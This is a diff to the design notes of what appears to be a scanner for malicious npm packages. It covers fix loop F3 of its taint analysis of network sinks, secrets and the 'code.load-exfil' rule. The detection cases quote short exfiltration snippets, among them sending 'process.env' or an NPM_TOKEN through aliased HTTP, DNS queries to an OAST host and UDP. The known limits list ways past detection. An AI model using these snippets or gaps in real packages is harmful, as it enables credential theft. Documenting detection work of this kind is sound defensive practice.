@@ -2624,7 +2624,105 @@ input fails its time bound, or its budget check, at 2359a3a). Outputs on ordinar
 unchanged: the existing tests pass as they were, and the old readings are compared on
 generated inputs where they are exact.
 
+## Fix loop F3 (2026-12-24)
+
+Network sinks and sources of the Stage 3 flows, read by what a name holds rather than how it
+is spelled (review of #8: R8-2, R8-3, R8-4, R8-9, R8-21; known issues K-2, K-7). See
+[decision 0038, addendum 2026-12-24 (F3)](../decisions/0038-per-package-guards.md#addendum-2026-12-24-fix-loop-f3-a-cap-chooses-it-never-hides)
+and [decision 0032, addendum 2026-12-24](../decisions/0032-step4-evaluation-protocol.md#addendum-2026-12-24-fix-loop-f3-own-vendor-keys-in-codeload-exfil).
+`EXTRACTOR_VERSION` 23; `code.load-exfil` v2. Each case below was reproduced at 2359a3a by a
+test in `tests/lang/test_network_sinks.py` or `tests/rules/test_load_exfil.py`.
+
+- **Names read by what they hold (R8-3, K-2).** `network_call` and the `write`/`end`/`send`
+  test read only the receiver's text (`_HTTP_CLIENT`, `_REQUEST_OBJECT`), so an aliased module
+  or a minified request name was neither a sink nor a source: `const h = require("https");
+  const r = h.request(o); r.write(JSON.stringify(process.env))`, `ax.post(...)` with `ax =
+  require("axios")`, `w.send(...)` on `new WebSocket(...)`, `h.get(u, res => ...eval...)`.
+  `lang.taint._Names` finds what a name is bound to (`x = value`, `const { get: g } =
+  require("https")`, `import { request as r } from "https"`, at most `MAX_BINDINGS` values a
+  name, `MAX_ALIAS_HOPS` names deep) through the file's word index when it is first asked,
+  with no query over the file. An object is then an HTTP client, DNS, a socket client or a
+  network module by its own text or any value it holds; a function is a network function by
+  its name or what it is bound to (`const g = https.get`, `q = promisify(dns.resolveTxt)`,
+  `require("node-fetch")`); a `write`/`end`/`send` receiver is a sink when its name says so or
+  when it holds what a network call returned (`_Names.produced`, also through `.on(...)`). The
+  narrow readings stay: `this.request(...)`, a database's `connect`, `Map#get` are not the
+  network. Remote-eval sources also include calls of local names a network function may be
+  bound to (`_alias_calls`: a linear text hint, `_ALIAS_HINT`, then the tree decides) and
+  `.then(eval)` (a code builder handed to a method of the value).
+- **DNS and UDP sinks (K-2).** DNS queries (`dns.resolve`, `resolveTxt`, `reverse`, a
+  `Resolver`'s, a destructured `resolve`), any call into a network module the file binds
+  other than configuration and servers (`dgram.createSocket`, `NOT_NETWORK`, as canary v4
+  reads them) and `new net.Socket()` are network calls; the cheap pre-parse hint also knows
+  `dns`, `dgram`, `net`, `tls` and `resolve*`. `dns.resolve(process.env.NPM_TOKEN +
+  ".t.oast.example")` and a socket's `s.send(process.env, 53, ip)` were missed.
+- **The machine's own name looked up is not sent (R8-21).** A DNS query sends only its name
+  (its first argument; a value anywhere else is not a sink), and a name that is the secret or
+  identity read itself (`dns.lookup(os.hostname(), cb)`, the LAN-address idiom, or a name
+  bound once to it: `_bare`) goes to the machine's resolver, not under an outside domain. It
+  still counts when the name is longer (`os.hostname() + ".x"`, a template, a name bound to
+  either, a parameter) or when the file chooses the resolver's servers (`setServers`).
+- **Authorization-like keys only in headers (R8-2).** `AUTH_HEADER` stopped a secret under any
+  matching key, also in a body: `{ token: process.env.NPM_TOKEN }` POSTed to an OAST host gave
+  no flow. A key now stops the secret only when its object literal is a request's headers
+  (`_headers`: the value of a `headers` property, through a ternary, `||` or a spread; given to
+  `new Headers(...)`; or bound to a name ending in `headers`).
+- **Destructured secrets (R8-4).** `const { NPM_TOKEN } = process.env`, `{ NPM_TOKEN: t }` and
+  `{ GITHUB_TOKEN = "" }` (and the same as an assignment) are `env:NAME` sources for each
+  secret-like key, followed from every use of the names they bind; a rest element (`...rest`)
+  is still the whole environment.
+- **Sources past the cap chosen, not cut by position (R8-9).** Only the first `MAX_SOURCES`
+  (16) sources by byte position were followed, so 16 harmless `fetch` calls or secret reads
+  ahead of a payload hid it. Past the cap `_chosen` takes the whole environment and
+  credential files before one variable or an identity read, then sources that run at load,
+  then sources from both ends of the file in turn (an injected payload is usually prepended
+  or appended); the load test is asked of the first 64 by kind and ends only. A file with at
+  most 16 sources is read as before.
+- **`code.load-exfil` v2: own-vendor keys (K-7).** The rule was over its benign budget (4.8 a
+  day against 3 on the W24 replay: `FLYING_FREE_TOKEN`, `GEMINI_API_KEY`, `PULSE_SECRET_KEY`,
+  `RAYBASE_ADMIN_COOKIE`, ... each sent to its own service). A flow that sends one
+  environment variable to the vendor it is named for is not counted (`own_vendor`): the
+  variable's vendor words (its `_`-separated words that are not generic, like `API`, `KEY`,
+  `TOKEN`, `SECRET`, each and run together) must equal the label the host's owner registered
+  (`api.openai.com` -> `openai`, `api.flying-free.app` -> `flyingfree`), or the host must be
+  one of a short table's (`GEMINI` -> `generativelanguage.googleapis.com`, `HF` ->
+  `huggingface.co`, `DATADOG`/`DD` -> `datadoghq.*`, `CLAUDE` -> `api.anthropic.com`). The host
+  is read only from a URL at the start of the call's first argument, or from one
+  `host`/`hostname` field of an options object. Never cut: a destination Stage 2 rates (an IP,
+  an OAST endpoint, a webhook: HIGH as before), the whole environment, an identity read or a
+  credential file, an unknown host, a `write`/`end`/`send`, a key with no vendor word
+  (`API_KEY`), another vendor's key, a look-alike (`api.openai.com.example.invalid`,
+  `openai-proxy.*`), and the vendors in `NEVER_OWN`, whose tokens publish code or push to
+  repositories (npm, yarn, GitHub, GitLab, PyPI, Docker: a worm sends a stolen `NPM_TOKEN` to
+  npm's own registry) or whose hosts serve anyone's content (clouds' buckets and functions,
+  Vercel, Netlify, Heroku, Cloudflare workers, Supabase, ngrok, Discord, Telegram, Slack,
+  paste and request-bin sites). Not measured on live data (the fix loop runs no replay).
+- **Cost.** A synthetic 3.1 MB bundle with 18,000 network calls and secret reads (the worst
+  shape for the new reading: every call is a source, and the cap's load test runs the calls
+  query): `remote_evals` 0.55 -> 1.16 s, `exfils` 0.61 -> 1.10 s on this VM; files with at
+  most 16 sources pay only the bindings asked about. The alias hint is linear (`a=a=a=...`,
+  2 MB: 5.2 s with an unbounded gap -> 0.14 s).
+
+`npm.canary-callback` v7 (Stage 2, [static.md](static.md#fix-loop-f3-2026-12-24)) shares
+`lang.at_load`'s readings: a file nested past the query depth counts as reaching the network
+(U9-1), and a method's object is read as every value its name holds (U9-2).
+
 ## Known limits
+
+- Stage 3 flows after fix loop F3: `_Names` reads a name's bindings file-wide (not by scope),
+  at most 8 values and 4 names deep, and only plain forms (`x = v`, one level of object
+  destructuring, imports); a network function kept in an object (`api.send = https.request`)
+  or a socket handed through a parameter is still read by its name. The source cap remains:
+  a payload in the middle of a file with more than 16 sources of its kind, all ranked ahead
+  of it, is not followed; files over `MAX_TAINT_BYTES` (4 MiB) get no flow analysis.
+  `process.env` destructured from `process` (`const { env: { NPM_TOKEN } } = process`) is
+  not a source. A DNS query through an alias whose name doesn't read as one (`const r =
+  dns.resolve; r(os.hostname())`) is read as any network call (the bare-name cut doesn't
+  apply: conservative). `code.load-exfil` v2's registrable label is approximate (no
+  public-suffix list: `x.co.uk` and the like only), so an attacker who registers
+  `<vendor>.<tld>` for a vendor outside `NEVER_OWN` and sends that vendor's key there is not
+  counted; a key sent to its vendor's API is what the code's own client does, and the
+  rule's HIGH destinations still apply.
 
 - Calls nested in calls thousands deep (fix loop F2, found while testing it, not fixed):
   `lang.at_load`'s readers find a call's enclosing function by climbing `parent` links, and
